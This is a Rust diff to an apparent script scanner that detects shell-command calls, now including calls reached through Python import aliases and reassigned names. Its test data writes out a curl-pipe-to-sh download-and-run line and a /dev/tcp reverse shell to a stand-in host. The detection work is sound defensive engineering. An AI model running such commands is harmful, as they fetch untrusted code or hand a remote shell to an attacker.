@@ -169,7 +169,14 @@ fn unescaped(raw: &str) -> (String, bool) {
 
 /// Does the word at `i` name one of these calls?
 pub(super) fn is_call(toks: &[Tok], i: usize, calls: &[&str], language: Language) -> bool {
-    let Some(word) = toks[i].word().filter(|w| w.len() <= 64) else { return false };
+    toks[i].word().is_some_and(|word| names_call(toks, i, word, calls, language))
+}
+
+/// Is `word`, which the word at `i` stands for, one of these calls?
+fn names_call(toks: &[Tok], i: usize, word: &str, calls: &[&str], language: Language) -> bool {
+    if word.len() > 64 {
+        return false;
+    }
     let lower = word.to_ascii_lowercase();
     // the last name of `child.exec`; `$db->exec` and `Db::exec` are a database's
     let member = matches!(language, Language::Node | Language::Ruby);
@@ -211,6 +218,8 @@ pub(super) struct Commands<'a> {
     pub language: Language,
     /// Names that stand for a text: `$shell = 'uname -a; /bin/sh -i';`.
     texts: HashMap<&'a str, &'a str>,
+    /// Names that stand for a module or a call: `from os import system as run`, `go = os.execute`.
+    aliases: HashMap<&'a str, String>,
     /// The command text that may still be read, of all the script's.
     left: usize,
     cut: Option<&'static str>,
@@ -218,7 +227,75 @@ pub(super) struct Commands<'a> {
 
 impl<'a> Commands<'a> {
     pub fn new(text: &'a str, language: Language, inside: bool, left: usize) -> Self {
-        Commands { toks: tokens(text, language, inside), language, texts: HashMap::new(), left, cut: None }
+        Commands {
+            toks: tokens(text, language, inside),
+            language,
+            texts: HashMap::new(),
+            aliases: HashMap::new(),
+            left,
+            cut: None,
+        }
+    }
+
+    /// Does the word at `i` name one of these calls, by its own name or one it was given?
+    fn calls(&self, i: usize, calls: &[&str]) -> bool {
+        if is_call(&self.toks, i, calls, self.language) {
+            return true;
+        }
+        let Some(word) = self.toks[i].word().filter(|w| !self.aliases.is_empty() && w.len() <= 64) else {
+            return false;
+        };
+        let (head, rest) = word.split_at(word.find('.').unwrap_or(word.len()));
+        self.aliases
+            .get(head)
+            .is_some_and(|full| names_call(&self.toks, i, &format!("{full}{rest}"), calls, self.language))
+    }
+
+    /// Python's names for what the `import` at `i` takes in: a module's (`import subprocess as sp`) or
+    /// those of its functions (`from os import system, popen as p`, `from os import *`).
+    fn import(&mut self, i: usize) {
+        let module = (i > 1 && self.toks[i - 2].word() == Some("from")).then(|| self.toks[i - 1].word()).flatten();
+        let mut j = i + 1;
+        while let Some(t) = self.toks.get(j) {
+            let name = match t.kind {
+                Kind::Op(b'(' | b',') => {
+                    j += 1;
+                    continue;
+                }
+                Kind::Op(b'*') => {
+                    let Some(module) = module else { return };
+                    for call in command_calls(self.language) {
+                        if let Some(name) = call.strip_prefix(module).and_then(|c| c.strip_prefix('.')) {
+                            self.aliases.insert(name, (*call).to_string());
+                        }
+                    }
+                    return;
+                }
+                Kind::Word(name) if name.len() <= 64 => name,
+                _ => return,
+            };
+            let renamed = self.toks.get(j + 1).filter(|t| t.word() == Some("as")).and(self.toks.get(j + 2));
+            let known_as = renamed.and_then(Tok::word).unwrap_or(name);
+            if module.is_some() || renamed.is_some() {
+                let full = module.map_or_else(|| name.to_string(), |module| format!("{module}.{name}"));
+                if full.len() <= 64 {
+                    self.aliases.insert(known_as, full);
+                }
+            }
+            j += if renamed.is_some() { 3 } else { 1 };
+            // the list goes on after a comma
+            if !self.toks.get(j).is_some_and(|t| t.is(b',')) {
+                return;
+            }
+        }
+    }
+
+    /// A name that the word at `i` gives to one of these calls itself: `run = os.system`.
+    fn name_call(&mut self, i: usize, name: &'a str, calls: &[&str]) {
+        let Some(word) = self.toks.get(i + 2).and_then(Tok::word) else { return };
+        if !self.toks.get(i + 3).is_some_and(|t| t.is(b'(')) && self.calls(i + 2, calls) {
+            self.aliases.insert(name, word.to_string());
+        }
     }
 
     /// The text given to the call at `i`: its strings, those of a list with blanks between them, and
@@ -315,8 +392,14 @@ impl<'a> Commands<'a> {
                 self.texts.insert(word, text);
                 continue;
             }
-            let runs_code = is_call(&self.toks, i, evals, self.language);
-            if !runs_code && !is_call(&self.toks, i, commands, self.language) {
+            if assigned {
+                self.name_call(i, word, commands);
+            } else if word == "import" && self.language == Language::Python {
+                self.import(i);
+            }
+            let runs_code = self.calls(i, evals);
+            let runs_command = self.calls(i, commands);
+            if !runs_code && !runs_command {
                 continue;
             }
             if self.left == 0 {
@@ -329,7 +412,7 @@ impl<'a> Commands<'a> {
             if runs_code {
                 code(Command { at, token: i, text: text.clone() });
             }
-            if is_call(&self.toks, i, commands, self.language) {
+            if runs_command {
                 command(Command { at, token: i, text });
             }
         }
@@ -415,6 +498,18 @@ mod tests {
         assert_eq!(joined_lines(&["curl -s http://x/a \\", "| sh"]), ["curl -s http://x/a | sh"]);
         assert_eq!(joined_lines(&["a &&", "b ||", "c", "d"]), ["a && b || c", "d"]);
         assert_eq!(joined_lines(&["# a |", "b"]), ["# a |", "b"]);
+        // a command that is not finished goes on after blank lines and comments
+        assert_eq!(joined_lines(&["a |", "", "  # b", "sh", ""]), ["a | sh", ""]);
+        assert_eq!(joined_lines(&["a | # b |", "sh", "a # b |", "c"]), ["a | sh", "a # b |", "c"]);
+        // a backslash takes the line end away, and no blank comes in its place
+        assert_eq!(joined_lines(&["cu\\", "rl x | s\\", "h"]), ["curl x | sh"]);
+        assert_eq!(joined_lines(&["a \\", "", "b"]), ["a", "b"]);
+        assert_eq!(joined_lines(&["a \\", "# b \\", "c"]), ["a # b \\", "c"]);
+        assert_eq!(joined_lines(&["a\\\\", "b"]), ["a\\\\", "b"]);
+        // no comment: inside quotes, a word or an expansion
+        assert_eq!(joined_lines(&["echo \"# a\" |", "b"]), ["echo \"# a\" | b"]);
+        assert_eq!(joined_lines(&["echo ${a#b} $# |", "b"]), ["echo ${a#b} $# | b"]);
+        assert_eq!(joined_lines(&["a\\", "#b |", "c"]), ["a#b | c"]);
     }
 
     #[test]
@@ -429,6 +524,18 @@ mod tests {
             ["bash -i >& /dev/tcp/x/1 0>&1"]
         );
         assert_eq!(texts("subprocess.run(['bash', '-c', 'id'])", Language::Python), ["bash -c id"]);
+        for text in [
+            "from os import system\nsystem('id')",
+            "from os import (getcwd,\n  system as s)\ns(\n  'id')",
+            "import os as o\no.system('id')",
+            "from subprocess import *\nrun('id', shell=True)",
+            "import sys, subprocess as sp\nsp.run(\n    'id',\n    shell=True,\n)",
+            "run = os.system\nrun('id')",
+        ] {
+            assert_eq!(texts(text, Language::Python), ["id"], "{text}");
+        }
+        assert!(texts("from x import system\nsystem('id')\ndef run(a): pass\nrun('a')", Language::Python).is_empty());
+        assert_eq!(texts("local go = os.execute\ngo(\n'id')", Language::Lua), ["id"]);
         assert_eq!(texts("system \"ls\"\nx = `id`", Language::Ruby), ["ls", "id"]);
         assert_eq!(texts("$db->exec('DELETE');\nshell_exec('id');", Language::Php), ["id"]);
         assert_eq!(texts("os.execute('id')", Language::Lua), ["id"]);
